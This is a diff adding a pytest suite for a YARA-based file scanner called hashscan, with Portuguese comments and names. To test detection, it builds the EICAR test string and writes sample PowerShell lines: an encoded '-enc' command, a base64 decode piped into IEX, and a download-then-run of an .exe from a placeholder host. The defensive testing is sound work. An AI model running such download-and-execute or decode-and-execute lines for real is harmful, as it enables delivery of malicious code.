@@ -1,0 +1,134 @@
+import json
+
+import pytest
+
+from hashscan.cli import main
+from hashscan.scanner import scan
+from hashscan.yara_engine import RulesError, YaraEngine
+
+# O EICAR é montado em tempo de execução, em pasta temporária, para que
+# nenhum arquivo do repositório contenha a assinatura completa.
+EICAR = (
+    "X5O!P%@AP[4\\PZX54(P^)7CC)7}$"
+    + "EICAR-STANDARD-ANTIVIRUS-TEST-FILE!"
+    + "$H+H*"
+).encode("ascii")
+
+
+def write_eicar(path):
+    try:
+        path.write_bytes(EICAR)
+        if path.read_bytes() != EICAR:
+            raise OSError
+    except OSError:
+        pytest.skip("o antivírus da máquina bloqueou o arquivo EICAR")
+
+
+@pytest.fixture(scope="module")
+def engine():
+    return YaraEngine()
+
+
+@pytest.fixture(autouse=True)
+def sem_base(monkeypatch, tmp_path):
+    monkeypatch.setenv("HASHSCAN_DB", str(tmp_path / "nao-existe.db"))
+
+
+def regras(findings):
+    return {f["rule"] for f in findings}
+
+
+def test_regras_embutidas_compilam(engine):
+    nomes = {f"{r.namespace}.{r.identifier}" for r in engine.list_rules()}
+    assert {"eicar.EICAR_Test_File", "powershell.PowerShell_Encoded_Command",
+            "powershell.PowerShell_Decode_And_Execute",
+            "download_execute.Script_Download_And_Execute"} <= nomes
+    assert all(r.description for r in engine.list_rules())
+
+
+def test_eicar_detectado(engine, tmp_path):
+    f = tmp_path / "eicar.com"
+    write_eicar(f)
+    assert regras(engine.scan_file(f)) == {"eicar.EICAR_Test_File"}
+
+
+def test_eicar_no_meio_de_arquivo_grande_nao_conta(engine, tmp_path):
+    f = tmp_path / "grande.bin"
+    f.write_bytes(b"A" * 500 + EICAR)
+    assert "eicar.EICAR_Test_File" not in regras(engine.scan_file(f))
+
+
+def test_powershell_codificado(engine, tmp_path):
+    f = tmp_path / "x.bat"
+    f.write_text("powershell.exe -NoProfile -enc " + "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA" * 2)
+    assert "powershell.PowerShell_Encoded_Command" in regras(engine.scan_file(f))
+
+
+def test_powershell_decodifica_e_executa(engine, tmp_path):
+    f = tmp_path / "x.ps1"
+    f.write_text("$c = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($s))\nIEX $c\n")
+    assert "powershell.PowerShell_Decode_And_Execute" in regras(engine.scan_file(f))
+
+
+def test_download_e_executa(engine, tmp_path):
+    f = tmp_path / "x.ps1"
+    f.write_text("Invoke-WebRequest https://exemplo.invalid/a.exe -OutFile a.exe\nStart-Process a.exe\n")
+    assert "download_execute.Script_Download_And_Execute" in regras(engine.scan_file(f))
+
+
+@pytest.mark.parametrize("conteudo", [
+    "Write-Host 'olá mundo'",
+    "Invoke-WebRequest https://exemplo.invalid/dados.json -OutFile dados.json",  # só baixa
+    "Start-Process notepad.exe",                                                 # só executa
+    "Get-Process | Where-Object CPU -gt 100",
+])
+def test_scripts_comuns_nao_sao_marcados(engine, tmp_path, conteudo):
+    f = tmp_path / "ok.ps1"
+    f.write_text(conteudo)
+    assert engine.scan_file(f) == []
+
+
+def test_scan_integra_yara(engine, tmp_path):
+    pasta = tmp_path / "p"
+    pasta.mkdir()
+    write_eicar(pasta / "eicar.com")
+    (pasta / "ok.txt").write_text("nada aqui")
+    report = scan(pasta, yara=engine)
+    assert [f.path for f in report.flagged] == [str(pasta / "eicar.com")]
+
+
+def test_regras_personalizadas_e_erro(tmp_path):
+    ok = tmp_path / "ok"
+    ok.mkdir()
+    (ok / "minha.yar").write_text('rule Teste { strings: $a = "segredo" condition: $a }')
+    eng = YaraEngine(ok)
+    f = tmp_path / "f.txt"
+    f.write_text("um segredo")
+    assert regras(eng.scan_file(f)) == {"minha.Teste"}
+
+    ruim = tmp_path / "ruim"
+    ruim.mkdir()
+    (ruim / "quebrada.yar").write_text("rule { condition: }")
+    with pytest.raises(RulesError, match="quebrada.yar"):
+        YaraEngine(ruim)
+
+    with pytest.raises(RulesError):
+        YaraEngine(tmp_path / "vazia-inexistente")
+
+
+def test_cli_scan_com_yara(tmp_path, capsys):
+    pasta = tmp_path / "p"
+    pasta.mkdir()
+    write_eicar(pasta / "eicar.com")
+    out = tmp_path / "r.json"
+    assert main(["scan", str(pasta), "-q", "--json", str(out)]) == 1
+    data = json.loads(out.read_text(encoding="utf-8"))
+    assert data["files"][0]["findings"][0]["rule"] == "eicar.EICAR_Test_File"
+    assert "[!]" in capsys.readouterr().out
+
+    assert main(["scan", str(pasta), "-q", "--no-yara"]) == 0
+
+
+def test_cli_rules(capsys):
+    assert main(["rules"]) == 0
+    assert "EICAR_Test_File" in capsys.readouterr().out
